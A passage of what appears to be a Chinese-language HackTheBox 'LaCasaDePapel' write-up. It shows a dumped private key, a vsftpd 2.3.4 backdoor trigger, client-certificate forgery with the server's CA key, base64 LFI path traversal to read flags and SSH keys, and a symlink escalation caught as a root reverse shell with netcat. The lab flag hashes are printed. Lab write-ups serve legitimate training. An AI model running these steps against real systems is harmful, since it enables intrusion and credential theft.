+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br></pre></td><td class="code"><pre><span class="line">-----BEGIN PRIVATE KEY-----</span><br><span class="line">MIIEvgIBADANBgkqhkiG9w0BAQEFAASCBKgwggSkAgEAAoIBAQDPczpU3s4Pmwdb</span><br><span class="line">7MJsi//m8mm5rEkXcDmratVAk2pTWwWxudo/FFsWAC1zyFV4w2KLacIU7w8Yaz0/</span><br><span class="line">2m+jLx7wNH2SwFBjJeo5lnz+ux3HB+NhWC/5rdRsk07h71J3dvwYv7hcjPNKLcRl</span><br><span class="line">uXt2Ww6GXj4oHhwziE2ETkHgrxQp7jB8pL96SDIJFNEQ1Wqp3eLNnPPbfbLLMW8M</span><br><span class="line">YQ4UlXOaGUdXKmqx9L2spRURI8dzNoRCV3eS6lWu3+YGrC4p732yW5DM5Go7XEyp</span><br><span class="line">s2BvnlkPrq9AFKQ3Y/AF6JE8FE1d+daVrcaRpu6Sm73FH2j6Xu63Xc9d1D989+Us</span><br><span class="line">PCe7nAxnAgMBAAECggEAagfyQ5jR58YMX97GjSaNeKRkh4NYpIM25renIed3C/3V</span><br><span class="line">Dj75Hw6vc7JJiQlXLm9nOeynR33c0FVXrABg2R5niMy7djuXmuWxLxgM8UIAeU89</span><br><span class="line">1+50LwC7N3efdPmWw/rr5VZwy9U7MKnt3TSNtzPZW7JlwKmLLoe3Xy2EnGvAOaFZ</span><br><span class="line">/CAhn5+pxKVw5c2e1Syj9K23/BW6l3rQHBixq9Ir4/QCoDGEbZL17InuVyUQcrb+</span><br><span class="line">q0rLBKoXObe5esfBjQGHOdHnKPlLYyZCREQ8hclLMWlzgDLvA/8pxHMxkOW8k3Mr</span><br><span class="line">uaug9prjnu6nJ3v1ul42NqLgARMMmHejUPry/d4oYQKBgQDzB/gDfr1R5a2phBVd</span><br><span class="line">I0wlpDHVpi+K1JMZkayRVHh+sCg2NAIQgapvdrdxfNOmhP9+k3ue3BhfUweIL9Og</span><br><span class="line">7MrBhZIRJJMT4yx/2lIeiA1+oEwNdYlJKtlGOFE+T1npgCCGD4hpB+nXTu9Xw2bE</span><br><span class="line">G3uK1h6Vm12IyrRMgl/OAAZwEQKBgQDahTByV3DpOwBWC3Vfk6wqZKxLrMBxtDmn</span><br><span class="line">sqBjrd8pbpXRqj6zqIydjwSJaTLeY6Fq9XysI8U9C6U6sAkd+0PG6uhxdW4++mDH</span><br><span class="line">CTbdwePMFbQb7aKiDFGTZ+xuL0qvHuFx3o0pH8jT91C75E30FRjGquxv+75hMi6Y</span><br><span class="line">sm7+mvMs9wKBgQCLJ3Pt5GLYgs818cgdxTkzkFlsgLRWJLN5f3y01g4MVCciKhNI</span><br><span class="line">ikYhfnM5CwVRInP8cMvmwRU/d5Ynd2MQkKTju+xP3oZMa9Yt+r7sdnBrobMKPdN2</span><br><span class="line">zo8L8vEp4VuVJGT6/efYY8yUGMFYmiy8exP5AfMPLJ+Y1J/58uiSVldZUQKBgBM/</span><br><span class="line">ukXIOBUDcoMh3UP/ESJm3dqIrCcX9iA0lvZQ4aCXsjDW61EOHtzeNUsZbjay1gxC</span><br><span class="line">9amAOSaoePSTfyoZ8R17oeAktQJtMcs2n5OnObbHjqcLJtFZfnIarHQETHLiqH9M</span><br><span class="line">WGjv+NPbLExwzwEaPqV5dvxiU6HiNsKSrT5WTed/AoGBAJ11zeAXtmZeuQ95eFbM</span><br><span class="line">7b75PUQYxXRrVNluzvwdHmZEnQsKucXJ6uZG9skiqDlslhYmdaOOmQajW3yS4TsR</span><br><span class="line">aRklful5+Z60JV/5t2Wt9gyHYZ6SYMzApUanVXaWCCNVoeq+yvzId0st2DRl83Vc</span><br><span class="line">53udBEzjt3WPqYGkkDknVhjD</span><br><span class="line">-----END PRIVATE KEY-----</span><br></pre></td></tr></table></figure>
+
+
+<p>创建客户端证书访问https</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># python触发vsftp 2.3.4 backdoor</span></span><br><span class="line">$ python -c <span class="string">&quot;from ftplib import FTP;ftp = FTP(host=&#x27;10.10.10.131&#x27;, user=&#x27;owef:)&#x27;, passwd=&#x27;123&#x27;);ftp.login()&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># openssl创建客户端证书</span></span><br><span class="line">$ openssl req -newkey rsa:2048 -keyout owef_key.pem -out owef_csr.pem -nodes -days 365 -subj <span class="string">&quot;/CN=Owefsad&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 在psysh中用服务器端证书创建客户端证书</span></span><br><span class="line"><span class="variable">$caKey</span> = file_get_contents(<span class="string">&#x27;/home/nairobi/ca.key&#x27;</span>);</span><br><span class="line"><span class="variable">$caCert</span> = file_get_contents(<span class="string">&quot;http://10.10.15.45/lacasadepapel.htb.crt&quot;</span>);</span><br><span class="line"><span class="variable">$userCsr</span> = file_get_contents(<span class="string">&quot;http://10.10.15.45/owef_csr.pem&quot;</span>);</span><br><span class="line"></span><br><span class="line"><span class="variable">$userCert</span> = openssl_csr_sign(<span class="variable">$userCsr</span>, <span class="variable">$caCert</span>, <span class="variable">$caKey</span>, 365, [<span class="string">&#x27;digest_alg&#x27;</span>=&gt;<span class="string">&#x27;sha256&#x27;</span>]);</span><br><span class="line"><span class="variable">$openssl_x509_export</span>(<span class="variable">$userCert</span>, <span class="variable">$userCrt</span>);</span><br><span class="line"></span><br><span class="line"><span class="comment"># 将$userCrt内容保存至owef_cert.pem</span></span><br><span class="line">$ <span class="built_in">echo</span> <span class="variable">$userCrt</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 利用owef的私钥和服务器端签名的cert导出p12格式的证书</span></span><br><span class="line">$ openssl pkcs12 -<span class="built_in">export</span> -clcerts -<span class="keyword">in</span> owef_cert.pem -inkey owef_key.pem -out owef.p12</span><br><span class="line"></span><br><span class="line"><span class="comment"># 创建owef.p12后, 通过curl访问</span></span><br><span class="line">$ curl --insecure --cert owef.p12 --cert-type p12 https://lacasadepapel.htb</span><br><span class="line">````</span><br><span class="line"></span><br><span class="line">访问https之后, 找到LFI漏洞，利用LFI漏洞读取berlin目录下的ssh私钥</span><br><span class="line">```sh</span><br><span class="line">$ curl --insecure --cert owef.p12 --cert-type p12 https://lacasadepapel.htb/\?path\=SEASON-1</span><br><span class="line">$ python -c <span class="string">&quot;print &#x27;U0VBU09OLTEvMDIuYXZp&#x27;.decode(&#x27;base64&#x27;)&quot;</span> =&gt; SEASON-1/02.avi</span><br><span class="line">$ python -c <span class="string">&quot;print &#x27;../user.txt&#x27;.encode(&#x27;base64&#x27;)&quot;</span> =&gt; Li4vdXNlci50eHQ=</span><br><span class="line">$ curl --insecure --cert owef.p12 --cert-type p12 https://lacasadepapel.htb/file/Li4vdXNlci50eHQ=  =&gt; 4dcbd172fc9c9ef2ff65c13448d9062d</span><br><span class="line"><span class="comment"># user.txt = 4dcbd172fc9c9ef2ff65c13448d9062d</span></span><br></pre></td></tr></table></figure>
+
+<p>利用berlin用户的id_rsa作为ssh私钥文件登陆professor用户<code>ssh -i id_rsa professor@10.10.10.131</code>进入professor用户下，接下来尝试获取root权限。</p>
+<blockquote>
+<p>Symblink</p>
+</blockquote>
+<p>每次遇到提权都不得不提一位大牛说的话”it’s easy if you know”</p>
+<p>进入ssh后，先后尝试LinEnum.sh收集信息、pspy64查看ssh用户登陆、退出时执行的命令及计划任务执行的命令，始终无法找到突破口，最后无意中发现可以在professor的home目录中创建memcached.js的软连接；然后又创建memcached.ini文件的软连接，获取root reverse shell</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br></pre></td><td class="code"><pre><span class="line">$ nc -lv 4444</span><br><span class="line">bash: cannot <span class="built_in">set</span> terminal process group (3558): Not a <span class="built_in">tty</span></span><br><span class="line">bash: no job control <span class="keyword">in</span> this shell</span><br><span class="line">bash-4.4# <span class="built_in">id</span></span><br><span class="line"><span class="built_in">id</span></span><br><span class="line">uid=0(root) gid=0(root) <span class="built_in">groups</span>=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)</span><br><span class="line">bash-4.4#  <span class="built_in">echo</span> <span class="string">&quot; &quot;</span>;<span class="built_in">echo</span> <span class="string">&quot;uname -a:&quot;</span>;<span class="built_in">uname</span> -a;<span class="built_in">echo</span> <span class="string">&quot; &quot;</span>;<span class="built_in">echo</span> <span class="string">&quot;hostname:&quot;</span>;hostname;<span class="built_in">echo</span> <span class="string">&quot; &quot;</span>;<span class="built_in">echo</span> <span class="string">&quot;id&quot;</span>;<span class="built_in">id</span>;<span class="built_in">echo</span> <span class="string">&quot; &quot;</span>;<span class="built_in">echo</span> <span class="string">&quot;ifconfig:&quot;</span>;/sbin/ifconfig -a;<span class="built_in">echo</span> <span class="string">&quot; &quot;</span>;<span class="built_in">echo</span> <span class="string">&quot;proof:&quot;</span>;<span class="built_in">cat</span> /root/root.txt 2&gt;/dev/null; <span class="built_in">echo</span> <span class="string">&quot; &quot;</span></span><br><span class="line"> <span class="string">&quot;proof:&quot;</span>;<span class="built_in">cat</span> /root/root.txt 2&gt;/dev/null; <span class="built_in">echo</span> <span class="string">&quot; &quot;</span>sbin/ifconfig -a;<span class="built_in">echo</span> <span class="string">&quot; &quot;</span>;<span class="built_in">echo</span></span><br><span class="line"></span><br><span class="line"><span class="built_in">uname</span> -a:</span><br><span class="line">Linux lacasadepapel 4.14.78-0-virt <span class="comment">#1-Alpine SMP Tue Oct 23 11:43:38 UTC 2018 x86_64 Linux</span></span><br><span class="line"></span><br><span class="line">hostname:</span><br><span class="line">lacasadepapel</span><br><span class="line"></span><br><span class="line"><span class="built_in">id</span></span><br><span class="line">uid=0(root) gid=0(root) <span class="built_in">groups</span>=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)</span><br><span class="line"></span><br><span class="line">ifconfig:</span><br><span class="line">eth0      Link encap:Ethernet  HWaddr 00:50:56:BD:40:9D</span><br><span class="line">          inet addr:10.10.10.131  Bcast:0.0.0.0  Mask:255.255.255.0</span><br><span class="line">          inet6 addr: dead:beef::250:56ff:febd:409d/64 Scope:Global</span><br><span class="line">          inet6 addr: fe80::250:56ff:febd:409d/64 Scope:Link</span><br><span class="line">          UP BROADCAST RUNNING MULTICAST  MTU:1500  Metric:1</span><br><span class="line">          RX packets:9550 errors:0 dropped:0 overruns:0 frame:0</span><br><span class="line">          TX packets:9368 errors:0 dropped:0 overruns:0 carrier:0</span><br><span class="line">          collisions:0 txqueuelen:1000</span><br><span class="line">          RX bytes:972699 (949.9 KiB)  TX bytes:1548975 (1.4 MiB)</span><br><span class="line"></span><br><span class="line">lo        Link encap:Local Loopback</span><br><span class="line">          inet addr:127.0.0.1  Mask:255.0.0.0</span><br><span class="line">          inet6 addr: ::1/128 Scope:Host</span><br><span class="line">          UP LOOPBACK RUNNING  MTU:65536  Metric:1</span><br><span class="line">          RX packets:358 errors:0 dropped:0 overruns:0 frame:0</span><br><span class="line">          TX packets:358 errors:0 dropped:0 overruns:0 carrier:0</span><br><span class="line">          collisions:0 txqueuelen:1000</span><br><span class="line">          RX bytes:223180 (217.9 KiB)  TX bytes:223180 (217.9 KiB)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">proof:</span><br><span class="line">586979c48efbef5909a23750cc07f511</span><br><span class="line"></span><br><span class="line">bash-4.4#</span><br></pre></td></tr></table></figure>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/privilege-escalation/" rel="tag"># privilege_escalation</a>
+              <a href="/tags/LFI/" rel="tag"># LFI</a>
+              <a href="/tags/ssl/" rel="tag"># ssl</a>
+              <a href="/tags/psysh/" rel="tag"># psysh</a>
+              <a href="/tags/php-function/" rel="tag"># php_function</a>
+              <a href="/tags/symblink/" rel="tag"># symblink</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/PasswordAttacks.html" rel="prev" title="PasswordAttacks">
+                  <i class="fa fa-angle-left"></i> PasswordAttacks
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/Python-Deserialize-Analyze.html" rel="next" title="Python Deserialize Analyze">
+                  Python Deserialize Analyze <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
